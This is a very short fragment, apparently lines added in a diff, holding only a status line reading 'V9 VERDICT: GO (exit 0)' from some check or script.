+
+V9 VERDICT: GO (exit 0)
